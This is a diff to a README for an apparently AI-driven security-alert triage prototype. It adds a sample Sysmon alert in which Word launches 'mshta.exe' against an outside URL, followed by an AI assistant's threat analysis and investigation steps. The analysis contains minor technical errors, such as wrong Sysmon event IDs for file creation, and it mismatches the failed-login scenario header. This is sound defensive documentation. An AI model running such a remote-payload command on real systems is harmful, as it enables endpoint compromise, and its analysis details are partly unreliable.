@@ -82,23 +82,65 @@ The current prototype follows this workflow:
 
 **Scenario:** Multiple failed authentication attempts against a Windows Server administrator account.
 
-The submitted alert may contain:
+## Sample Input:{
+```code
+  "sid": "scheduler__admin__search__RMD5h8i9j0k1l2m3n4o5_at_1798702500_108",
+  "search_name": "Suspicious LOLBin Execution with Remote Payload",
+  "app": "search",
+  "owner": "admin",
+  "results_link": "https://corp.local",
+  "result": {
+    "_time": "2026-12-31T12:44:10.804+05:30",
+    "index": "wineventlog",
+    "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+    "EventCode": "1",
+    "host": "SALES-LAPTOP-12",
+    "User": "CORP\\p.thomas",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe http://cdn-assets-update.com"
+  }
+}
+```
+## Response of the AI Assistant:
+```code
+### Alert Analysis: Suspicious LOLBin Execution with Remote Payload
 
-- Windows Event ID: 4625
-- Target Account: administrator
-- Source IP: 192.168.1.105
-- Logon Type: 3
-- Failed Attempts: 18 within two minutes
+**1. Threat Identification**
+* **Malicious Process:** `mshta.exe` (Microsoft HTML Application) is being executed as a standalone process, which is highly anomalous for a legitimate Windows environment where it typically runs as a child of other Office applications.
+* **Execution Method:** The command line shows `mshta.exe http://cdn-assets-update.com`. This indicates the use of **MSHTA** (Microsoft HTML Application) to download and execute code from an external URL. MSHTA is commonly abused by threat actors to bypass security controls because it executes arbitrary scripts (often JavaScript or VBScript) downloaded from the internet.
+* **Payload Source:** The domain `cdn-assets-update.com` appears to be a command-and-control (C2) server or a dropper hosting malicious payloads. Legitimate Microsoft update servers do not use this naming convention or host executable content via MSHTA.
+* **Context:** The parent process is `WINWORD.EXE`, suggesting the attack may have originated from a document opened by the user, potentially containing a macro-enabled file (e.g., `.docm`, `.xlsm`) that triggered the download and execution of the remote payload.
 
-The assistant analyses the supplied information and generates a report containing:
+**2. Severity Assessment: HIGH**
+* **Reasoning:** This represents a confirmed attempt to execute arbitrary code remotely on a corporate endpoint. If successful, this could lead to:
+ * Installation of ransomware or trojans.
+ * Lateral movement within the network.
+ * Credential theft via keyloggers or credential dumping tools.
+ * Bypassing application whitelisting if `mshta.exe` is not explicitly allowed in EDR policies (though Sysmon detected it, indicating detection rules are active).
 
-1. Threat assessment.
-2. Severity assessment.
-3. Suspicious indicators.
-4. Potential attack classification.
-5. Recommended investigation steps.
+**3. Recommended Investigation Steps**
+*Do not invent missing evidence; focus on verifying the following based on available logs and data:*
 
-The generated assessment is intended to support the analyst, not replace manual investigation.
+1. **Verify User Activity:**
+ * Check `CORP\\p.thomas`'s activity in the last hour to confirm if they opened any documents or accessed external websites prior to the event time (`2026-12-31T12:44:10`).
+ * Review browser history and file open events for that user on `SALES-LAPTOP-12`.
+
+2. **Analyze Network Traffic:**
+ * Query the firewall or network flow logs for outbound connections from `SALES-LAPTOP-12` to `cdn-assets-update.com` at the specific timestamp.
+ * Determine the protocol used (likely HTTP/HTTPS) and check if any data was exfiltrated or large downloads occurred.
+
+3. **Inspect Endpoint Forensics:**
+ * Review Sysmon Event ID 1 (Process Creation) logs on `SALES-LAPTOP-12` for additional child processes spawned by `mshta.exe`. Look for known malware signatures in the process tree.
+ * Check for file creation events (Sysmon Event ID 4 or 6) immediately following the execution to see if a dropper or payload was saved locally.
+
+4. **Review Document Metadata:**
+ * If possible, locate the document opened by `WINWORD.EXE` and check its properties for macros enabled or suspicious scripts embedded within it.
+
+5. **Isolate the Host:**
+ * Given the HIGH severity and remote execution attempt, isolate `SALES-LAPTOP-12` from the network to prevent potential lateral movement while forensic analysis is conducted.
+============================================================
+```
 
 ## Installation and Usage
 
